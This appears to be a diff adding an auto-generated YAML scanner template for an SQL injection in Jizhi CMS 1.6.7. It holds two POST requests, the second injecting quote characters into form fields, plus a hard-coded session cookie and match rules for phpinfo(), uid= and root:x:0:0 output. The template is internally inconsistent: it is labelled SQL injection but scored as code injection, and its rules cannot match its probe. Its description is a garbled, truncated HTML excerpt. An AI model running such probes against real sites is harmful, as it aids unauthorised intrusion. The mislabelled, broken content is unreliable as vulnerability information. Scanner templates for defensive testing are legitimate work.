@@ -1,0 +1,99 @@
+Id:
+VulnIde: 'vuln-Tss-6279'
+Name: 'PHP 代码审计学习 -- 极致 CMS1.6.7 SQL 注入'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/user/release.html'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/84.0.4147.105 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,\*/\*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Referer: http://192.168.0.111/user/release.html
+      Cookie: PHPSESSID=or47icmjn28rlqojj35trmgik3
+    PostData: |-
+      id=&isshow=&molds=article&tid=2&title=1&keywords=1&litpic=&file\_litpic=&description=1&submit=%E6%8F%90%E4%BA%A4&body=%3Cp%3E1%3C%2Fp%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/user/release/id/57/molds/article.html'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/84.0.4147.105 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,\*/\*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Referer: http://192.168.0.111/user/release/id/57/molds/article.html
+      Cookie: PHPSESSID=or47icmjn28rlqojj35trmgik3
+    PostData: |-
+      id=57&isshow=0&tid=2&title=1%27&keywords=1%27'&litpic=&file\_litpic=&description=1%27&submit=%E6%8F%90%E4%BA%A4&body=%3Cp%3E1%26%2339%3B%3C%2Fp%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      phpinfo()
+      uid=
+      root:x:0:0
+      eval(
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-94'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】PHP 代码审计学习 -- 极致 CMS1.6.7 SQL 注入
+  
+  【复现要点（语料节选）】
+  %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s"%3Ehttps://mp.weixin.qq.com/s%3C/a%3E?__biz=MjM5NDUxMTI2NA==&mid=2247484599&idx=1&sn=2e14ee08659c761bb99ea95ba8c6fa95&chksm=a687e47891f06d6ecba03b45779157736d7760a097cccde74790b95e02a1306256d876076193&scene=126&sessionid=1602140929&key=4cf40c946f4d610c619e019c63059a44ab6d06a8d17c8c6f146906a12af69aded7c0d71e58b7f270145b3198f0bad739acca13b0e5c2123bda03ebce445ac29631a94be02614bb0fca7f60f9143a1d76d0c309bf65bd1cd66b8055f6a202895b7ea3414d4b5b5dfa6f7d692d252b3eac2f096f9c0a526b4dd40e3abcbb470933&ascene=1&uin=ODk4MDE0MDEy&devicetype=Windows+10+x64&version=62090529&lang=zh_CN&exportkey=AbHVPpfVNXuWCcc%2FmJA9%2FEE%3D&pass_ticket=MIT9gkwI%2Flz0hRXozp3zz%2FJGT8%2BgZgLCOBodXSLzGMJddkuYKwJy1I14m7NOwIdt&wx_header=0)%3C/p%3E
+  %3Cp%3E%3Cstrong%3E一、前言%3C/strong%3E%3C/p%3E
+  %3Cp%3E最近在学习 php 代码审计，在 cnvd 发现极致 cms 中 sql 注入问题挺多的，本文针对极致 cms1.6.7 进行多处 sql 注入审计。可能存在部分理解偏差的地方，还请师傅们指正。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719683988640082.png" alt="image"%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecms下载链接：
+  http
+  
+  【判定依据】代码执行回显特征即判定。
+  【语料来源】xsssql（xsssql/aid-12380）
+Solution: |-
+  避免将不可信输入传入 eval/包含/模板引擎，使用白名单路由；升级受影响框架。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112380
+  https://mp.weixin.qq.com/s
+  https://mp.weixin.qq.com/s%3C/a%3E?__biz=MjM5NDUxMTI2NA==&mid=2247484599&idx=1&sn=2e14ee08659c761bb99ea95ba8c6fa95&chksm=a687e47891f06d6ecba03b45779157736d7760a097cccde74790b95e02a1306256d876076193&scene=126&sessionid=1602140929&key=4cf40c946f4d610c619e019c63059a44ab6d06a8d17c8c6f146906a12af69aded7c0d71e58b7f270145b3198f0bad739acca13b0e5c2123bda03ebce445ac29631a94be02614bb0fca7f60f9143a1d76d0c309bf65bd1cd66b8055f6a202895b7ea3414d4b5b5dfa6f7d692d252b3eac2f096f9c0a526b4dd40e3abcbb470933&ascene=1&uin=ODk4MDE0MDEy&devicetype=Windows+10+x64&version=62090529&lang=zh_CN&exportkey=AbHVPpfVNXuWCcc%2FmJA9%2FEE%3D&pass_ticket=MIT9gkwI%2Flz0hRXozp3zz%2FJGT8%2BgZgLCOBodXSLzGMJddkuYKwJy1I14m7NOwIdt&wx_header=0
+  https://mp.weixin.qq.com/s?\_\_biz=MjM5NDUxMTI2NA==&mid=2247484599&idx=1&sn=2e14ee08659c761bb99ea95ba8c6fa95&chksm=a687e47891f06d6ecba03b45779157736d7760a097cccde74790b95e02a1306256d876076193&scene=126&sessionid=1602140929&key=4cf40c946f4d610c619e019c63059a44ab6d06a8d17c8c6f146906a12af69aded7c0d71e58b7f270145b3198f0bad739acca13b0e5c2123bda03ebce445ac29631a94be02614bb0fca7f60f9143a1d76d0c309bf65bd1cd66b8055f6a202895b7ea3414d4b5b5dfa6f7d692d252b3eac2f096f9c0a526b4dd40e3abcbb470933&ascene=1&uin=ODk4MDE0MDEy&devicetype=Windows+10+x64&version=62090529&lang=zh\_CN&exportkey=AbHVPpfVNXuWCcc%2FmJA9%2FEE%3D&pass\_ticket=MIT9gkwI%2Flz0hRXozp3zz%2FJGT8%2BgZgLCOBodXSLzGMJddkuYKwJy1I14m7NOwIdt&wx\_header=0
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PHP 代码审计学习 -- 极致 CMS1.6.7 SQL 注入
+    Description: |
+      【语料描述】PHP 代码审计学习 -- 极致 CMS1.6.7 SQL 注入
+      
+      【复现要点（语料节选）】
+      %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s"%3Ehttps://mp.weixin.qq.com/s%3C/a%3E?__biz=MjM5NDUxMTI2NA==&mid=2247484599&idx=1&sn=2e14ee08659c761bb99ea95ba8c6fa95&chksm=a687e47891f06d6ecba03b45779157736d7760a097cccde74790b95e02a1306256d876076193&scene=126&sessionid=1602140929&key=4cf40c946f4d610c619e019c63059a44ab6d06a8d17c8c6f146906a12af69aded7c0d71e58b7f270145b3198f0bad739acca13b0e5c2123bda03ebce445ac29631a94be02614bb0fca7f60f9143a1d76d0c309bf65bd1cd66b8055f6a202895b7ea3414d4b5b5dfa6f7d692d252b3eac2f096f9c0a526b4dd40e3abcbb470933&ascene=1&uin=ODk4MDE0MDEy&devicetype=Windows+10+x64&version=62090529&lang=zh_CN&exportkey=AbHVPpfVNXuWCcc%2FmJA9%2FEE%3D&pass_ticket=MIT9gkwI%2Flz0hRXozp3zz%2FJGT8%2BgZgLCOBodXSLzGMJddkuYKwJy1I14m7NOwIdt&wx_header=0)%3C/p%3E
+      %3Cp%3E%3Cstrong%3E一、前言%3C/strong%3E%3C/p%3E
+      %3Cp%3E最近在学习 php 代码审计，在 cnvd 发现极致 cms 中 sql 注入问题挺多的，本文针对极致 cms1.6.7 进行多处 sql 注入审计。可能存在部分理解偏差的地方，还请师傅们指正。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719683988640082.png" alt="image"%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecms下载链接：
+      http
+      
+      【判定依据】代码执行回显特征即判定。
+      【语料来源】xsssql（xsssql/aid-12380）
+    Solution: |
+      避免将不可信输入传入 eval/包含/模板引擎，使用白名单路由；升级受影响框架。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Code Injection (xsssql aid-12380)
+    Description: |
+      [Corpus] Code Injection in the component described by the article (aid-12380). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Avoid feeding untrusted input into eval/include/template engines; use allowlisted routing and upgrade affected frameworks.
+    AffectedProducts: ""
